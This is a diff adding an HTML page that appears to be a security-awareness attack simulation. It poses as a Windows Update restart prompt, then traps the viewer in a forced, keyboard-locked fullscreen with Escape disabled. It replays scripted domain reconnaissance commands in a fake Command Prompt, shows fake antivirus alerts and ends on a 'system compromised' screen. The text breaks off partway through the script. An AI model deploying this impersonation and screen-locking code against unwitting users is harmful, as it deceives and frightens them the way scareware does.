@@ -1,0 +1,880 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow,noarchive,nosnippet">
+<title>Windows Update</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Segoe+UI:wght@300;400;600;700&display=swap');
+
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{color-scheme:dark}
+  html,body{height:100%;overflow:hidden}
+
+  body{
+    background:#000;
+    color:#fff;
+    font-family:'Segoe UI',system-ui,sans-serif;
+    font-size:14px;
+    line-height:1.4;
+    user-select:none;
+    cursor:default;
+  }
+
+  /* -- FAKE WINDOWS 11 UPDATE TOAST (launcher) -- */
+  #launcher{
+    position:fixed;inset:0;z-index:100;
+    background:linear-gradient(160deg,#04395e 0%,#1b6ca8 35%,#2980b9 50%,#1a5276 75%,#0b3d5e 100%);
+    display:flex;align-items:center;justify-content:center;
+    font-family:'Segoe UI','Segoe UI Variable',system-ui,-apple-system,sans-serif;
+  }
+  .wu-toast{
+    width:360px;max-width:94vw;
+    background:#fff;
+    border-radius:8px;
+    box-shadow:0 4px 24px rgba(0,0,0,.18),0 1px 4px rgba(0,0,0,.08);
+    animation:wu-in .3s ease-out;
+    overflow:hidden;
+  }
+  @keyframes wu-in{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}
+  /* Header row: icon + app name + ... + X */
+  .wu-hdr{
+    padding:12px 8px 0 14px;display:flex;align-items:center;
+  }
+  .wu-hdr-left{display:flex;align-items:center;gap:7px;flex:1}
+  .wu-hdr-left span{font-size:12px;color:#888;font-weight:400}
+  .wu-hdr-right{display:flex;align-items:center}
+  .wu-hx{
+    width:30px;height:30px;display:flex;align-items:center;justify-content:center;
+    background:none;border:none;color:#999;font-size:14px;cursor:pointer;border-radius:4px;
+  }
+  .wu-hx:hover{background:#f0f0f0;color:#333}
+  /* Body */
+  .wu-bd{padding:6px 16px 12px}
+  .wu-bd h2{font-size:14px;font-weight:600;color:#1a1a1a;margin:0 0 5px;line-height:1.35}
+  .wu-bd p{font-size:12.5px;color:#5a5a5a;margin:0;line-height:1.5}
+  /* 3 action buttons row */
+  .wu-acts{
+    padding:4px 12px 14px;display:flex;gap:8px;
+  }
+  .wu-ab{
+    flex:1;display:flex;flex-direction:column;align-items:center;gap:5px;
+    padding:12px 4px 10px;border-radius:4px;cursor:pointer;
+    background:#fbfbfb;border:1px solid #e0e0e0;
+    transition:background .1s;font-family:inherit;
+  }
+  .wu-ab:hover{background:#f0f0f0}
+  .wu-ab svg{width:20px;height:20px}
+  .wu-ab span{font-size:11.5px;color:#1a1a1a;text-align:center;line-height:1.3}
+
+  /* -- ESC POPUP -- */
+  #esc-popup{
+    position:fixed;inset:0;z-index:9999;
+    background:rgba(0,0,0,.85);
+    display:none;align-items:center;justify-content:center;
+    animation:esc-in .15s ease-out;
+  }
+  @keyframes esc-in{from{opacity:0}to{opacity:1}}
+  .esc-box{
+    background:#2d2d2d;border:2px solid #c42b1c;border-radius:8px;
+    padding:32px 48px;text-align:center;max-width:460px;
+    box-shadow:0 0 60px rgba(196,43,28,.3);
+  }
+  .esc-box .ico{font-size:48px;color:#c42b1c;margin-bottom:16px}
+  .esc-box h2{font-size:18px;color:#c42b1c;letter-spacing:2px;margin-bottom:12px;font-weight:600}
+  .esc-box p{font-size:13px;color:#888;line-height:1.7}
+
+  /* -- DESKTOP -- */
+  #desktop{
+    display:none;
+    position:fixed;inset:0;
+    background:linear-gradient(160deg,#0a1628 0%,#0f2027 30%,#203a43 60%,#2c5364 100%);
+    flex-direction:column;
+  }
+
+  /* Desktop icons */
+  .desk-area{flex:1;position:relative;padding:16px}
+  .desk-icon{
+    display:flex;flex-direction:column;align-items:center;gap:4px;
+    width:76px;padding:6px 4px;border-radius:6px;cursor:default;
+    position:absolute;
+  }
+  .desk-icon:hover{background:rgba(255,255,255,.06)}
+  .desk-icon svg{width:40px;height:40px}
+  .desk-icon span{font-size:11px;color:#fff;text-align:center;text-shadow:0 1px 3px rgba(0,0,0,.8);line-height:1.3}
+
+  /* Taskbar */
+  .taskbar{
+    height:48px;background:rgba(32,32,32,.85);
+    backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);
+    border-top:1px solid rgba(255,255,255,.08);
+    display:flex;align-items:center;justify-content:center;
+    padding:0 12px;flex-shrink:0;position:relative;
+  }
+  .tb-center{display:flex;align-items:center;gap:2px}
+  .tb-item{
+    width:40px;height:36px;display:flex;align-items:center;justify-content:center;
+    border-radius:6px;cursor:default;transition:background .12s;
+  }
+  .tb-item:hover{background:rgba(255,255,255,.08)}
+  .tb-item.active{background:rgba(255,255,255,.06)}
+  .tb-item.active::after{
+    content:'';position:absolute;bottom:3px;width:16px;height:3px;
+    background:#4cc2ff;border-radius:2px;
+  }
+  .tb-item svg{width:22px;height:22px;fill:#fff}
+  .tb-search{
+    width:180px;height:32px;background:rgba(255,255,255,.06);
+    border:1px solid rgba(255,255,255,.08);border-radius:20px;
+    display:flex;align-items:center;gap:8px;padding:0 12px;
+    margin-right:8px;
+  }
+  .tb-search svg{width:14px;height:14px;fill:#999;flex-shrink:0}
+  .tb-search span{font-size:12px;color:#999}
+  .tb-tray{
+    position:absolute;right:12px;display:flex;align-items:center;gap:8px;
+    font-size:11px;color:#ccc;
+  }
+  .tb-tray svg{width:16px;height:16px;fill:#ccc}
+
+  /* CMD window */
+  #cmd-win{
+    position:fixed;
+    inset:0;
+    width:100%;height:100%;
+    display:none;
+    flex-direction:column;
+    border-radius:0;
+    overflow:hidden;
+    z-index:50;
+    animation:cmd-open .3s ease-out;
+  }
+  @keyframes cmd-open{from{opacity:0;transform:scale(.92) translateY(20px)}to{opacity:1;transform:none}}
+  .cmd-titlebar{
+    height:36px;background:#1e1e1e;
+    display:flex;align-items:center;justify-content:space-between;
+    padding:0 8px;flex-shrink:0;
+  }
+  .cmd-tb-left{display:flex;align-items:center;gap:8px}
+  .cmd-tb-left svg{width:14px;height:14px}
+  .cmd-tb-left span{font-size:12px;color:#aaa}
+  .cmd-tb-btns{display:flex;gap:0}
+  .cmd-tb-btn{
+    width:46px;height:36px;display:flex;align-items:center;justify-content:center;
+    background:transparent;border:none;color:#999;font-size:11px;cursor:default;
+  }
+  .cmd-tb-btn:hover{background:rgba(255,255,255,.08)}
+  .cmd-tb-btn.close:hover{background:#c42b1c;color:#fff}
+  .cmd-body{
+    flex:1;background:#0c0c0c;
+    padding:8px 12px;overflow-y:auto;
+    font-family:'JetBrains Mono','Cascadia Mono','Consolas',monospace;
+    font-size:13px;line-height:1.7;color:#ccc;
+  }
+  .cmd-body::-webkit-scrollbar{width:5px}
+  .cmd-body::-webkit-scrollbar-track{background:#0c0c0c}
+  .cmd-body::-webkit-scrollbar-thumb{background:#333;border-radius:3px}
+  .cmd-line{white-space:pre-wrap;word-break:break-all}
+  .cmd-prompt{color:#ddd}
+  .cmd-output{color:#999}
+  .cmd-highlight{color:#39ff14}
+  .cmd-error{color:#ff5555}
+  .cmd-cursor{
+    display:inline-block;width:8px;height:15px;
+    background:#ccc;animation:curblink .7s step-end infinite;
+    vertical-align:text-bottom;margin-left:1px;
+  }
+  @keyframes curblink{0%,100%{opacity:1}50%{opacity:0}}
+
+  /* Toast notifications */
+  .toast-container{
+    position:fixed;right:16px;bottom:60px;z-index:200;
+    display:flex;flex-direction:column-reverse;gap:8px;
+    width:360px;max-width:90vw;
+  }
+  .toast{
+    background:rgba(44,44,44,.92);
+    backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);
+    border:1px solid rgba(255,255,255,.08);
+    border-radius:8px;padding:14px 16px;
+    box-shadow:0 4px 20px rgba(0,0,0,.5);
+    animation:toast-in .3s ease-out;
+    display:flex;gap:12px;align-items:flex-start;
+  }
+  @keyframes toast-in{from{opacity:0;transform:translateX(60px)}to{opacity:1;transform:none}}
+  .toast.out{animation:toast-out .3s ease-in forwards}
+  @keyframes toast-out{to{opacity:0;transform:translateX(60px)}}
+  .toast-icon{flex-shrink:0;width:20px;height:20px;margin-top:2px}
+  .toast-icon svg{width:20px;height:20px}
+  .toast-content{flex:1;min-width:0}
+  .toast-app{font-size:11px;color:#888;margin-bottom:2px}
+  .toast-title{font-size:13px;font-weight:600;color:#fff;margin-bottom:2px}
+  .toast-msg{font-size:12px;color:#aaa;line-height:1.5}
+
+  /* Final overlay */
+  #final-overlay{
+    position:fixed;inset:0;z-index:300;
+    background:rgba(0,0,0,.95);
+    display:none;align-items:center;justify-content:center;
+    flex-direction:column;gap:16px;
+  }
+  #final-overlay .f-icon{font-size:64px;color:#ff3333;animation:sp 1.5s ease-in-out infinite}
+  @keyframes sp{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.6;transform:scale(1.05)}}
+  #final-overlay .f-title{font-size:clamp(18px,3vw,28px);font-weight:700;color:#ff3333;letter-spacing:3px;text-align:center}
+  #final-overlay .f-sub{font-size:14px;color:#666;text-align:center;max-width:600px;line-height:1.7}
+  #final-overlay .f-stats{font-size:12px;color:#444;margin-top:12px;text-align:center;line-height:1.8}
+
+  @media(max-width:600px){
+    #cmd-win{inset:0;width:100%;height:100%}
+    .toast-container{width:90vw;right:5vw}
+  }
+</style>
+</head>
+<body>
+
+<!-- ESC POPUP -->
+<div id="esc-popup">
+  <div class="esc-box">
+    <div class="ico">&#9888;</div>
+    <h2>ACCESS DENIED</h2>
+    <p>Escape is disabled. Your system is locked.</p>
+    <p style="color:#555;font-size:11px;margin-top:12px">Remote session active - keyboard input restricted.</p>
+  </div>
+</div>
+
+<!-- STEP 1: FAKE WINDOWS 11 UPDATE TOAST -->
+<div id="launcher">
+  <div class="wu-toast">
+    <div class="wu-hdr">
+      <div class="wu-hdr-left">
+        <!-- Windows Update icon: two circular arrows, like the real one -->
+        <svg width="14" height="14" viewBox="0 0 16 16" fill="none">
+          <path d="M14 8A6 6 0 004.47 3.73l-.93-.93A7.18 7.18 0 0115.18 8H14z" fill="#0078d4"/>
+          <path d="M2 8a6 6 0 009.53 4.27l.93.93A7.18 7.18 0 01.82 8H2z" fill="#0078d4"/>
+          <path d="M3.54 2.1l.35 2.72 2.72-.35" stroke="#0078d4" stroke-width="1.2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M12.46 13.9l-.35-2.72-2.72.35" stroke="#0078d4" stroke-width="1.2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+        <span>Windows Update</span>
+      </div>
+      <div class="wu-hdr-right">
+        <button class="wu-hx" title="Plus">&#8943;</button>
+        <button class="wu-hx" id="win-close" title="Fermer">&#215;</button>
+      </div>
+    </div>
+    <div class="wu-bd">
+      <h2>Un redemarrage est necessaire</h2>
+      <p>Des mises a jour importantes doivent etre installees. Nous redemarrerons l'appareil en dehors de vos heures d'activite, ou vous pouvez planifier le redemarrage.</p>
+    </div>
+    <div class="wu-acts">
+      <button class="wu-ab" id="btn-go">
+        <!-- Clock/restart icon (outline, thin) -->
+        <svg viewBox="0 0 20 20" fill="none" stroke="#1a1a1a" stroke-width="1.2" stroke-linecap="round">
+          <circle cx="10" cy="10" r="8"/>
+          <path d="M10 5v5l3.5 2"/>
+        </svg>
+        <span>Redemarrer<br>maintenant</span>
+      </button>
+      <button class="wu-ab" id="btn-dismiss">
+        <!-- Calendar icon (outline, thin) -->
+        <svg viewBox="0 0 20 20" fill="none" stroke="#1a1a1a" stroke-width="1.2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="2.5" y="3.5" width="15" height="13.5" rx="1.5"/>
+          <path d="M2.5 7.5h15"/>
+          <path d="M6.5 1.5v3M13.5 1.5v3"/>
+        </svg>
+        <span>Choisir<br>une heure</span>
+      </button>
+      <button class="wu-ab" id="btn-tonight">
+        <!-- Moon icon (outline, thin) - crescent -->
+        <svg viewBox="0 0 20 20" fill="none" stroke="#1a1a1a" stroke-width="1.2" stroke-linecap="round">
+          <path d="M14.2 13.5A7 7 0 016.5 5.8a7 7 0 107.7 7.7z"/>
+        </svg>
+        <span>Redemarrer<br>plus tard</span>
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- STEP 2: DESKTOP -->
+<div id="desktop">
+  <div class="desk-area">
+    <!-- Desktop icons -->
+    <div class="desk-icon" style="top:16px;left:16px">
+      <svg viewBox="0 0 48 48" fill="none"><rect x="8" y="6" width="32" height="36" rx="3" fill="#3a3a3a" stroke="#666" stroke-width="1"/><rect x="14" y="26" width="20" height="12" rx="1" fill="#555"/><path d="M24 18l-6-6h12l-6 6z" fill="#888"/></svg>
+      <span>Recycle Bin</span>
+    </div>
+    <div class="desk-icon" style="top:100px;left:16px">
+      <svg viewBox="0 0 48 48" fill="none"><rect x="6" y="12" width="36" height="26" rx="3" fill="#3a3a3a" stroke="#666" stroke-width="1"/><rect x="18" y="38" width="12" height="3" rx="1" fill="#555"/><rect x="14" y="41" width="20" height="2" rx="1" fill="#444"/><circle cx="24" cy="25" r="6" fill="#4cc2ff" opacity=".3"/></svg>
+      <span>This PC</span>
+    </div>
+    <div class="desk-icon" style="top:184px;left:16px">
+      <svg viewBox="0 0 48 48" fill="none"><path d="M8 14l4-6h24l4 6v26a2 2 0 01-2 2H10a2 2 0 01-2-2V14z" fill="#e8a735"/><path d="M8 14h32v26a2 2 0 01-2 2H10a2 2 0 01-2-2V14z" fill="#f0c04a"/></svg>
+      <span>Projects</span>
+    </div>
+    <div class="desk-icon" style="top:268px;left:16px">
+      <svg viewBox="0 0 48 48" fill="none"><path d="M8 14l4-6h24l4 6v26a2 2 0 01-2 2H10a2 2 0 01-2-2V14z" fill="#3580c4"/><path d="M8 14h32v26a2 2 0 01-2 2H10a2 2 0 01-2-2V14z" fill="#4a9ae5"/></svg>
+      <span>Documents</span>
+    </div>
+    <div class="desk-icon" style="top:352px;left:16px">
+      <svg viewBox="0 0 48 48" fill="none"><rect x="10" y="8" width="28" height="32" rx="2" fill="#217346"/><path d="M16 18h16M16 24h16M16 30h12" stroke="#fff" stroke-width="1.5" opacity=".7"/></svg>
+      <span>Budget_2026.xlsx</span>
+    </div>
+
+    <!-- CMD window (appears later) -->
+    <div id="cmd-win">
+      <div class="cmd-titlebar">
+        <div class="cmd-tb-left">
+          <svg viewBox="0 0 16 16" fill="#ccc"><path d="M2 3h12v1H2zm0 4l5 3-5 3V7z"/></svg>
+          <span>Command Prompt</span>
+        </div>
+        <div class="cmd-tb-btns">
+          <div class="cmd-tb-btn">&#9472;</div>
+          <div class="cmd-tb-btn">&#9723;</div>
+          <div class="cmd-tb-btn close">&#10005;</div>
+        </div>
+      </div>
+      <div class="cmd-body" id="cmd-body">
+        <div class="cmd-line"><span class="cmd-output">Microsoft Windows [Version 10.0.22631.4460]</span></div>
+        <div class="cmd-line"><span class="cmd-output">(c) Microsoft Corporation. All rights reserved.</span></div>
+        <div class="cmd-line">&nbsp;</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Taskbar -->
+  <div class="taskbar">
+    <div class="tb-center">
+      <!-- Start -->
+      <div class="tb-item" style="position:relative">
+        <svg viewBox="0 0 24 24"><path d="M3 5.5l8-.9v8.4H3V5.5zm0 13l8 .9V11H3v7.5zM13 4.4l8-1.1V13h-8V4.4zm0 15.2l8 1.1V11h-8v8.6z"/></svg>
+      </div>
+      <div class="tb-search">
+        <svg viewBox="0 0 16 16"><path d="M11.742 10.344a6.5 6.5 0 10-1.397 1.398h-.001l3.85 3.85a1 1 0 001.415-1.414l-3.85-3.85zm-5.242.656a5 5 0 110-10 5 5 0 010 10z"/></svg>
+        <span>Search</span>
+      </div>
+      <!-- File Explorer -->
+      <div class="tb-item">
+        <svg viewBox="0 0 24 24"><path d="M4 6l3-2h4l2 2h7a2 2 0 012 2v10a2 2 0 01-2 2H4a2 2 0 01-2-2V8a2 2 0 012-2z"/></svg>
+      </div>
+      <!-- Edge -->
+      <div class="tb-item">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10" fill="none" stroke="#fff" stroke-width="1.5"/><path d="M7 14c1 3 4 5 7 4s4-4 3-7" stroke="#fff" stroke-width="1.5" fill="none"/></svg>
+      </div>
+      <!-- Outlook -->
+      <div class="tb-item">
+        <svg viewBox="0 0 24 24"><rect x="3" y="6" width="18" height="13" rx="2" fill="none" stroke="#fff" stroke-width="1.5"/><path d="M3 8l9 5 9-5" stroke="#fff" stroke-width="1.5" fill="none"/></svg>
+      </div>
+      <!-- Teams -->
+      <div class="tb-item">
+        <svg viewBox="0 0 24 24"><rect x="4" y="5" width="16" height="14" rx="2" fill="none" stroke="#fff" stroke-width="1.5"/><circle cx="10" cy="11" r="2" fill="#fff" opacity=".7"/><circle cx="15" cy="10" r="1.5" fill="#fff" opacity=".5"/></svg>
+      </div>
+      <!-- CMD (appears active later) -->
+      <div class="tb-item" id="tb-cmd" style="display:none;position:relative">
+        <svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="16" rx="2" fill="none" stroke="#fff" stroke-width="1.5"/><path d="M7 14l3-3-3-3M12 15h5" stroke="#fff" stroke-width="1.5" fill="none"/></svg>
+      </div>
+    </div>
+    <div class="tb-tray">
+      <svg viewBox="0 0 16 16"><path d="M1 12l3-8h8l3 8H1zm5-6l-2 5h8l-2-5H6z"/></svg>
+      <svg viewBox="0 0 16 16"><path d="M8 2a6 6 0 016 6H2a6 6 0 016-6zM3 10h10v1H3v-1z"/></svg>
+      <svg viewBox="0 0 16 16"><path d="M2 4h8v9H2V4zm9 1h3v7h-3V5z"/></svg>
+      <span id="tb-time">10:47</span>
+      <span id="tb-date">09/10/2026</span>
+    </div>
+  </div>
+</div>
+
+<!-- Toast container -->
+<div class="toast-container" id="toasts"></div>
+
+<!-- Final overlay -->
+<div id="final-overlay">
+  <div class="f-icon">&#9888;</div>
+  <div class="f-title">YOUR SYSTEM HAS BEEN COMPROMISED</div>
+  <div class="f-sub">An attacker gained full access to this workstation, stole credentials, exfiltrated sensitive files and established persistent backdoor access to the corporate network.</div>
+  <div class="f-stats">
+    Files exfiltrated: 42 - Data stolen: 467 MB<br>
+    Credentials compromised: 8 accounts - Persistence: active<br>
+    Event logs: wiped - Detection status: too late
+  </div>
+</div>
+
+<script>
+(function(){
+'use strict';
+
+const $=id=>document.getElementById(id);
+
+// Disable right-click, dev tools
+document.addEventListener('contextmenu',e=>e.preventDefault());
+document.addEventListener('dblclick',e=>e.preventDefault());
+document.addEventListener('keydown',e=>{
+  // AltGr reports ctrl+alt on Windows: let it through so @ and # can be typed
+  if(e.getModifierState('AltGraph'))return;
+  const k=(e.key||'').toLowerCase();
+  if(e.ctrlKey&&!e.shiftKey&&!e.altKey&&['a','c','v','x','z'].includes(k))return;
+  if(!simStarted&&(k==='f5'||(e.ctrlKey&&k==='r')))return;
+  if(/^f\d+$/.test(k)||e.ctrlKey||e.altKey||e.metaKey||k==='meta'||k==='os')e.preventDefault();
+});
+
+// Fullscreen + Keyboard Lock
+let simStarted=false;
+
+function goFS(){
+  document.documentElement.requestFullscreen().catch(()=>{});
+}
+
+let wakeLock=null;
+async function reqWake(){try{wakeLock=await navigator.wakeLock.request('screen')}catch(e){}}
+
+document.addEventListener('fullscreenchange',async()=>{
+  if(document.fullscreenElement){
+    if(navigator.keyboard&&navigator.keyboard.lock){
+      try{await navigator.keyboard.lock()}catch(e){}
+    }
+    reqWake();
+  }else{
+    if(navigator.keyboard&&navigator.keyboard.unlock) navigator.keyboard.unlock();
+    if(wakeLock){try{await wakeLock.release();wakeLock=null}catch(e){}}
+    if(simStarted) setTimeout(goFS,150);
+  }
+});
+document.addEventListener('visibilitychange',()=>{
+  if(!document.hidden&&simStarted&&!document.fullscreenElement) setTimeout(goFS,150);
+});
+window.addEventListener('focus',()=>{
+  if(simStarted&&!document.fullscreenElement) setTimeout(goFS,200);
+});
+// Browsers refuse fullscreen without a user gesture, so any click or key restores it
+['click','keydown'].forEach(ev=>document.addEventListener(ev,()=>{
+  if(simStarted&&!document.fullscreenElement)goFS();
+},true));
+
+document.addEventListener('keydown',e=>{
+  if(e.ctrlKey&&e.shiftKey&&(e.key==='q'||e.key==='Q')){
+    e.preventDefault();
+    simStarted=false;
+    if(document.fullscreenElement) document.exitFullscreen();
+    if(navigator.keyboard&&navigator.keyboard.unlock) navigator.keyboard.unlock();
+    return;
+  }
+});
+
+let escTimer=null;
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'&&simStarted){
+    e.preventDefault();e.stopPropagation();
+    $('esc-popup').style.display='flex';
+    clearTimeout(escTimer);
+    escTimer=setTimeout(()=>{$('esc-popup').style.display='none'},2200);
+    if(!document.fullscreenElement)goFS();
+  }
+});
+
+// Load config from admin panel
+fetch('config.json').then(r=>r.json()).then(data=>{
+  if(data&&data.global)CFG=Object.assign(CFG,data);
+}).catch(()=>{});
+
+// Clock
+function updateClock(){
+  const now=new Date();
+  const h=String(now.getHours()).padStart(2,'0');
+  const m=String(now.getMinutes()).padStart(2,'0');
+  $('tb-time').textContent=h+':'+m;
+  const d=String(now.getDate()).padStart(2,'0');
+  const mo=String(now.getMonth()+1).padStart(2,'0');
+  $('tb-date').textContent=d+'/'+mo+'/'+now.getFullYear();
+}
+
+// Set realistic time on fake update popup
+(function(){
+  const now=new Date();
+  const m=now.getMinutes()-Math.floor(Math.random()*12+3);
+  const t=$('update-time');
+  if(t)t.textContent=String(now.getHours()).padStart(2,'0')+':'+String((m+60)%60).padStart(2,'0');
+})();
+
+// Launch
+function launch(){
+  simStarted=true;
+  $('launcher').style.display='none';
+  $('desktop').style.display='flex';
+  goFS();
+  updateClock();
+  _origSetInterval(updateClock,30000);
+  setTimeout(openCmd,2500);
+}
+
+$('launcher').addEventListener('click',launch);
+
+// CMD window
+const cmdBody=$('cmd-body');
+
+function addCmdLine(html){
+  const d=document.createElement('div');
+  d.className='cmd-line';
+  d.innerHTML=html;
+  cmdBody.appendChild(d);
+  cmdBody.scrollTop=cmdBody.scrollHeight;
+}
+
+function typeText(container,text,cls,speed,cb){
+  const span=document.createElement('span');
+  if(cls)span.className=cls;
+  container.appendChild(span);
+  const cur=document.createElement('span');
+  cur.className='cmd-cursor';
+  container.appendChild(cur);
+  let i=0;
+  speed=speed||30;
+  const iv=setInterval(()=>{
+    if(i<text.length){
+      span.textContent+=text[i];i++;
+      cmdBody.scrollTop=cmdBody.scrollHeight;
+    }else{
+      clearInterval(iv);cur.remove();
+      if(cb)setTimeout(cb,200);
+    }
+  },speed+Math.random()*20);
+}
+
+function showOutput(lines,cb,delay){
+  delay=delay||40;
+  let i=0;
+  const iv=setInterval(()=>{
+    if(i<lines.length){
+      addCmdLine('<span class="cmd-output">'+lines[i]+'</span>');
+      i++;
+    }else{
+      clearInterval(iv);
+      if(cb)setTimeout(cb,300);
+    }
+  },delay);
+}
+
+function runCmd(prompt,cmd,output,cb,opts){
+  opts=opts||{};
+  const line=document.createElement('div');
+  line.className='cmd-line';
+  line.innerHTML='<span class="cmd-prompt">'+prompt+'</span>';
+  cmdBody.appendChild(line);
+  cmdBody.scrollTop=cmdBody.scrollHeight;
+
+  typeText(line,cmd,'',opts.speed||30,()=>{
+    addCmdLine('');
+    if(output&&output.length>0){
+      showOutput(output,()=>{
+        addCmdLine('');
+        if(cb)cb();
+      },opts.outDelay||40);
+    }else{
+      if(cb)cb();
+    }
+  });
+}
+
+// Toast notifications
+let toastCount=0;
+function showToast(app,title,msg,iconColor,duration){
+  const container=$('toasts');
+  const t=document.createElement('div');
+  t.className='toast';
+  const shieldSvg='<svg viewBox="0 0 20 20" fill="'+iconColor+'"><path d="M10 1l7 3v5c0 4.5-3 8.5-7 10-4-1.5-7-5.5-7-10V4l7-3z"/><text x="10" y="14" text-anchor="middle" font-size="11" font-weight="700" fill="#fff">!</text></svg>';
+  t.innerHTML='<div class="toast-icon">'+shieldSvg+'</div><div class="toast-content"><div class="toast-app">'+app+'</div><div class="toast-title">'+title+'</div><div class="toast-msg">'+msg+'</div></div>';
+  container.appendChild(t);
+  toastCount++;
+  setTimeout(()=>{
+    t.classList.add('out');
+    setTimeout(()=>t.remove(),300);
+  },duration||5000);
+}
+
+// Config - loaded from config.json, fallback to defaults
+let CFG={
+  global:{company:'ACME Corp',domain:'corp.local',domainShort:'CORP',network:'10.0.0.0/24'},
+  users:[
+    {name:'Jean Martin',login:'j.martin',email:'j.martin@corp.local',role:'CFO',dept:'Finance',salary:'95,000'},
+    {name:'Sophie Dupont',login:'s.dupont',email:'s.dupont@corp.local',role:'HR Director',dept:'HR',salary:'82,000'},
+    {name:'Alexandre Bernard',login:'a.bernard',email:'a.bernard@corp.local',role:'CTO',dept:'IT',salary:'105,000'},
+    {name:'Marie Lefevre',login:'m.lefevre',email:'m.lefevre@corp.local',role:'Accountant',dept:'Finance',salary:'52,000'},
+    {name:'Thomas Moreau',login:'t.moreau',email:'t.moreau@corp.local',role:'Sys Admin',dept:'IT',salary:'58,000'}
+  ],
+  servers:[
+    {hostname:'SRV-DC01',ip:'10.0.0.25',role:'Domain Controller',os:'Windows Server 2022'},
+    {hostname:'SRV-FS01',ip:'10.0.0.30',role:'File Server',os:'Windows Server 2022'},
+    {hostname:'SRV-SQL01',ip:'10.0.0.35',role:'SQL Server',os:'Windows Server 2022'},
+    {hostname:'SRV-EXCH01',ip:'10.0.0.40',role:'Exchange Server',os:'Windows Server 2019'}
+  ],
+  workstations:['WS-PC001','WS-PC002','WS-PC003','WS-PC004'],
+  reverseshell:{
+    attackerIP:'185.247.71.42',country:'RU',cve:'CVE-2026-21412',
+    victimUser:'j.martin',victimPC:'WS-PC003',
+    desktopFiles:['Budget_2027.xlsx','Passwords.txt','Contrat_Confidentiel.pdf']
+  }
+};
+
+function srv(role){
+  const s=CFG.servers.find(s=>s.role.toLowerCase().includes(role.toLowerCase()));
+  return s||{hostname:'SRV-UNKNOWN',ip:'10.0.0.99'};
+}
+function usr(i){return CFG.users[i%CFG.users.length]||{name:'User',login:'user',email:'user@local',role:'Employee',dept:'General',salary:'50,000'};}
+function vic(){return CFG.reverseshell||{attackerIP:'185.247.71.42',country:'RU',cve:'CVE-2026-21412',victimUser:'j.martin',victimPC:'WS-PC003',desktopFiles:[]};}
+function dom(){return CFG.global.domain||'corp.local';}
+function domS(){return CFG.global.domainShort||'CORP';}
+function edr(){return CFG.global.edrName||'Microsoft Defender for Endpoint';}
+function atkIP(){return vic().attackerIP;}
+function victimLogin(){return vic().victimUser;}
+function victimPC(){return vic().victimPC;}
+function dcHost(){return srv('Domain Controller').hostname;}
+function dcIP(){return srv('Domain Controller').ip;}
+function fsHost(){return srv('File Server').hostname;}
+
+function buildUserList(){
+  const logins=CFG.users.map(u=>u.login);
+  logins.push('svc_backup','svc_sql','svc_print','krbtgt','Guest');
+  const rows=[];
+  for(let i=0;i<logins.length;i+=3){
+    rows.push(logins.slice(i,i+3).map(l=>(l+'                    ').slice(0,24)).join(''));
+  }
+  return rows;
+}
+
+function findAdmin(){
+  const adm=CFG.users.find(u=>u.role&&u.role.toLowerCase().includes('admin'));
+  return adm?adm:{login:'admin.ti',name:'Admin IT'};
+}
+
+function buildCommands(){
+  const v=victimLogin();
+  const pc=victimPC();
+  const d=dom();
+  const ds=domS();
+  const dc=dcHost();
+  const dcI=dcIP();
+  const fs=fsHost();
+  const aIP=atkIP();
+  const adm=findAdmin();
+  const admLogin=adm.login||'admin.ti';
+  const P='C:\\Users\\'+v+'&gt;';
+  const subnet=(CFG.global.network||'10.0.0.0/24').split('/')[0].split('.').slice(0,3).join('.');
+  const wsIP=subnet+'.'+((parseInt((pc||'').replace(/\D/g,''))||103)%254||103);
+
+  return {prompt:P, commands:[
+    {cmd:'whoami',output:[ds.toLowerCase()+'\\'+v]},
+    {cmd:'hostname',output:[pc]},
+    {cmd:'ipconfig',output:[
+      '','Windows IP Configuration','',
+      'Ethernet adapter Ethernet0:','',
+      '   Connection-specific DNS Suffix  . : '+d,
+      '   IPv4 Address. . . . . . . . . . . : '+wsIP,
+      '   Subnet Mask . . . . . . . . . . . : 255.255.255.0',
+      '   Default Gateway . . . . . . . . . : '+wsIP.replace(/\.\d+$/,'.1'),
+      '   DNS Servers . . . . . . . . . . . : '+dcI
+    ],toast:{app:edr(),title:'Threat found',msg:'PUA:Win32/CobaltStrike.A detected in memory process',color:'#FFC107',delay:3000}},
+    {cmd:'net user /domain',output:[
+      '','The request will be processed at a domain controller for domain '+d+'.','',
+      'User accounts for \\\\'+dc+'.'+d,'',
+      '-------------------------------------------------------------------',
+      ...buildUserList(),
+      'The command completed successfully.'
+    ]},
+    {cmd:'net group "Domain Admins" /domain',output:[
+      'Group name     Domain Admins',
+      'Comment        Designated administrators of the domain','',
+      'Members','',
+      '-------------------------------------------------------------------',
+      'Administrator            '+admLogin,
+      'The command completed successfully.'
+    ],toast:{app:edr(),title:'Real-time protection off',msg:'Real-time protection has been turned off by your organization',color:'#c42b1c',delay:4000}},
+    {cmd:'dir C:\\Users\\'+v+'\\Desktop',output:[
+      ' Volume in drive C is OS',
+      ' Volume Serial Number is 4A2B-7F3E','',
+      ' Directory of C:\\Users\\'+v+'\\Desktop','',
+      '09/10/2026  08:14    &lt;DIR&gt;          .',
+      '09/10/2026  08:14    &lt;DIR&gt;          ..',
+      ...(vic().desktopFiles||['Budget_2026.xlsx','VPN_Access_Notes.txt','Client_Contacts.xlsx']).map((f,i)=>{
+        const sizes=['2,847,293','483,219','1,204,871','24,576','891,402','3,145,728'];
+        return '09/'+String(i%28+1).padStart(2,'0')+'/2026  1'+(i%10)+':22         '+sizes[i%sizes.length]+' '+f;
+      }),
+      '               '+(vic().desktopFiles||[]).length+' File(s)      5,451,361 bytes'
+    ]},
